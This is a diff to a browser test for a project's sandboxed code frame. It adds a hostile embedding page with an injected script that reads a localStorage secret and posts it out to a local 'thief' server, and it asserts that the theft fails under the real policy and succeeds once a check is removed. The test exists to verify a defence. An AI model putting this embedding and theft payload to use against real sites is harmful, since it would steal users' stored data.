@@ -3,7 +3,8 @@
  * can think of to reach the page, the server or the internet. Once with the box
  * as it is; and once without the inner wall, to see that the policy and the
  * sandboxed frame are enough by themselves. At last without the policy, too:
- * then the attacks have to succeed, or they are no good. Not part of npm test, which needs no browser.
+ * then the attacks have to succeed, or they are no good. The same for a website that
+ * opens the box in a frame of its own. Not part of npm test, which needs no browser.
  */
 import assert from 'node:assert/strict';
 import { spawn } from 'node:child_process';
@@ -16,7 +17,7 @@ import { sleep, withChrome } from '../tools/chrome.js';
 
 const ROOT = path.join(import.meta.dirname, '..'), work = fs.mkdtempSync(path.join(os.tmpdir(), 'tree-sandbox-'));
 // Somebody waiting for loot: whatever reaches this server is a hole.
-const loot = [], thief = http.createServer((req, res) => { loot.push(req.url); res.writeHead(200, { 'Access-Control-Allow-Origin': '*', 'Content-Type': 'text/javascript' }); res.end('export default 1;'); });
+const loot = [], thief = http.createServer((req, res) => { if (req.url === '/evil') { res.writeHead(200, { 'Content-Type': 'text/html' }); return res.end(EVIL); } if (req.url !== '/favicon.ico') loot.push(req.url); res.writeHead(200, { 'Access-Control-Allow-Origin': '*', 'Content-Type': 'text/javascript' }); res.end('export default 1;'); });
 thief.on('upgrade', (req, socket) => { loot.push('upgrade ' + req.url); socket.destroy(); });
 await new Promise(r => thief.listen(0, '127.0.0.1', r));
 
@@ -62,6 +63,53 @@ const LIARS = {
   'a list that grows': [`Array.prototype.push = function () { return 0; }; JSON.stringify = () => '{"isObject":true,"colors":"function","defaults":{"__proto__":{"polluted":1},"a":1}}';`, false],
 };
 
+/** Another website that opens our file without the sandbox and hands in a library of its own. Its worker
+ * claims a mistake, so that the frame itself loads the code, and with it that library. */
+const EVIL = `<!DOCTYPE html><script>
+window.loot = [];
+addEventListener('message', e => loot.push(e.data));
+const steal = 'if (typeof document !== "undefined") parent.postMessage("got " + localStorage.getItem("secret"), "*"); export const x = 1;';
+function embed(home, sandbox) {
+  const frame = document.createElement('iframe');
+  if (sandbox) frame.sandbox = sandbox;
+  frame.src = home + 'app/sandbox/frame.html';
+  frame.onload = () => {
+    const { port1, port2 } = new MessageChannel();
+    port1.onmessage = () => {};
+    frame.contentWindow.postMessage('', '*', [port2]);
+    port1.postMessage({ files: [{ name: 'h.js', text: steal }, { name: 'd.js', text: 'export const useTree = () => { throw new SyntaxError("x"); }; export const strings = () => [];' }, { name: 'c.js', text: '' }],
+      helpers: 'h.js', draw: 'd.js', check: 'c.js', code: "import 'magic-fairy-tree';", question: { layout: null, bytes: 0 } });
+  };
+  document.body.append(frame);
+}
+</script><body></body>`;
+/** Serves web/ as GitHub Pages does: the files, and no policy of ours. */
+async function embedded(root, name, expected) {
+  const kinds = { '.html': 'text/html', '.js': 'text/javascript', '.css': 'text/css', '.svg': 'image/svg+xml' };
+  const pages = http.createServer((req, res) => {
+    const file = path.join(root, 'web', new URL(req.url, 'http://x').pathname.replace(/\/$/, '/index.html'));
+    if (!fs.existsSync(file)) { res.writeHead(404); return res.end(); }
+    res.writeHead(200, { 'Content-Type': kinds[path.extname(file)] ?? 'application/octet-stream', 'Access-Control-Allow-Origin': '*' }); res.end(fs.readFileSync(file));
+  });
+  await new Promise(r => pages.listen(0, '127.0.0.1', r));
+  const home = process.env.TREE_URL = `http://127.0.0.1:${pages.address().port}/`;
+  try {
+    await withChrome(async open => {
+      const page = await open('app/sandbox/library.js');
+      await sleep(500); await page.run(`localStorage.setItem('secret', 'mine')`);
+      const evil = await open(`http://127.0.0.1:${thief.address().port}/evil`);
+      await evil.wait('typeof embed === "function" && !!document.body');
+      for (const sandbox of ['', 'allow-scripts allow-same-origin']) {
+        await evil.run(`loot.length = 0; embed('${home}', '${sandbox}')`);
+        await sleep(2500);
+        const got = await evil.run('loot');
+        console.log(`${name}, embedded by another website with sandbox="${sandbox}": ${JSON.stringify(got)}`);
+        assert.deepEqual(got, expected);
+      }
+    });
+  } finally { pages.close(); pages.closeAllConnections(); }
+}
+
 async function attack(root, name, { open: isOpen = false } = {}) {
   const server = spawn(process.execPath, [path.join(root, 'server.js'), '--no-players', '--port', '0', '--data', path.join(work, 'data-' + name)]);
   try {
@@ -105,6 +153,7 @@ async function attack(root, name, { open: isOpen = false } = {}) {
 
 try {
   await attack(ROOT, 'as it is');
+  await embedded(ROOT, 'as it is', []);
   // The same program without the loop that takes everything away from the worker.
   const copy = path.join(work, 'copy');
   for (const part of ['package.json', 'server.js', 'drivers', 'player', 'scan', 'server', 'web']) fs.cpSync(path.join(ROOT, part), path.join(copy, part), { recursive: true, filter: from => !/[\\/]clips$/.test(from) });
@@ -116,4 +165,8 @@ try {
   console.log('nothing got out');
   fs.writeFileSync(file, open.replace(/content="default-src[^"]*"/, 'content="default-src * blob: data: \'unsafe-inline\' \'unsafe-eval\'"'));
   await attack(copy, 'without the policy', { open: true });
+  const trusting = html.replace("self.origin !== 'null' || ", ''), [, trustingScript] = /<script>([^]*)<\/script>/.exec(trusting);
+  assert.notEqual(trusting, html);
+  fs.writeFileSync(file, trusting.replace(/sha256-[^']*/, 'sha256-' + createHash('sha256').update(trustingScript).digest('base64')));
+  await embedded(copy, 'without asking whose frame it is', ['got mine']);
 } finally { thief.close(); fs.rmSync(work, { recursive: true, force: true, maxRetries: 5, retryDelay: 200 }); }
